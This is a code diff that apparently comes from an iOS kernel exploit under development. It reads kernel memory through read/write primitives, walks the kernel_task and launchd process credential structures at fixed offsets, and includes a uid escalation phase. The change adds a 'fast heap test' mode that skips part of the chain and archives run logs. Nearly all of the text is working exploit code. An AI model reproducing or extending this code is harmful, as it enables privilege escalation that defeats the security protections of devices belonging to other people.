@@ -154,6 +154,11 @@ static NSString *SystemValue(const char *name)
         [self appendNow:text];
     }
     self.suppressRunLog = NO;
+    // v78: archive previous log before truncating (panic logs were lost)
+    NSString *archive = [[path stringByDeletingPathExtension]
+        stringByAppendingFormat:@"_prev.%@", path.pathExtension ?: @"txt"];
+    [[NSFileManager defaultManager] removeItemAtPath:archive error:nil];
+    [[NSFileManager defaultManager] copyItemAtPath:path toPath:archive error:nil];
     [[NSFileManager defaultManager] createFileAtPath:path
                                             contents:[NSData data]
                                           attributes:nil];
@@ -1570,12 +1575,23 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     // dump in A3 already has the authoritative uid/euid values.
     [self append:@"A4 SKIP proc dump elided (saves ~50 ANE loads for A5/B)"];
 
+    // v78: FAST HEAP TEST — skip A5/A6/A7 to halve ANE loads and avoid
+    // the A6 kernel_task chain walk that killed 2/3 runs.
+    BOOL fastHeapTest = YES;
+    uint64_t launchdProcRo = 0, launchdUcred = 0;
+    uint64_t kernelProcRo = 0, kernelCredPtr = 0;
+    uint32_t kernelUID = UINT32_MAX;
+    if (fastHeapTest) {
+        [self append:@"A5-A7 SKIP — fast heap test mode (saves ~30 ANE loads)"];
+        goto phase_b;
+    }
+
     // A5: Resolve launchd (PID 1)
     uint64_t lc = 0, lt = 0, lp = 0, lthread = 0, ltro = 0, lcred = 0;
     BOOL lResolved = [self chainResolveFull:1 c:&lc t:&lt p:&lp
                                      thread:&lthread tro:&ltro
                                  credential:&lcred];
-    uint64_t launchdProcRo = 0, launchdUcred = 0;
+    launchdProcRo = 0; launchdUcred = 0;
     if (lp) krw_kreadbuf(lp + 0x18, &launchdProcRo, sizeof(launchdProcRo));
     if ([self chainLooksLikeKernelPointer:launchdProcRo])
         krw_kreadbuf(launchdProcRo + 0x30, &launchdUcred, sizeof(launchdUcred));
@@ -1606,11 +1622,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     BOOL kResolved = [self chainResolveFull:0 c:&kc t:&kt p:&kp
                                      thread:&kthread tro:&ktro
                                 credential:&kcred];
-    uint64_t kernelProcRo = 0, kernelCredPtr = 0;
+    kernelProcRo = 0; kernelCredPtr = 0;
     if (kp) krw_kreadbuf(kp + 0x18, &kernelProcRo, sizeof(kernelProcRo));
     if ([self chainLooksLikeKernelPointer:kernelProcRo])
         krw_kreadbuf(kernelProcRo + 0x30, &kernelCredPtr, sizeof(kernelCredPtr));
-    uint32_t kernelUID = UINT32_MAX;
+    kernelUID = UINT32_MAX;
     if ([self chainLooksLikeKernelPointer:kernelCredPtr])
         krw_kreadbuf(kernelCredPtr + 0x18, &kernelUID, sizeof(kernelUID));
     fprintf(stderr, "INTEGRAL A6: kernel ok=%d proc=%llx procRo=%llx cred=%llx uid=%u\n",
@@ -1649,6 +1665,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     // ============================================================
     // PHASE B — safe writes (scratch test + uid escalation)
     // ============================================================
+phase_b:
     fprintf(stderr, "INTEGRAL: === PHASE B === safe writes\n");
     [self append:@"=== PHASE B: safe writes ==="];
 
@@ -1718,6 +1735,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         : @"F2-B heap write FAILED"]];
     } else {
         [self append:@"B1b SKIP no proc pointer"];
+    }
+
+    // v78: in fast heap test mode, we got our answer — skip escalation
+    if (fastHeapTest) {
+        [self append:[NSString stringWithFormat:
+            @"FAST_HEAP_TEST DONE heapWriteOK=%d — skipping B2/B3/C/D",
+            heapWriteOK ? 1 : 0]];
+        goto session_end;
     }
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
@@ -2079,6 +2104,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     // ============================================================
     // FINAL SUMMARY
     // ============================================================
+session_end:
     uint32_t finalUID = (uint32_t)getuid();
     uint32_t finalEUID = (uint32_t)geteuid();
     uint32_t finalGID = (uint32_t)getgid();
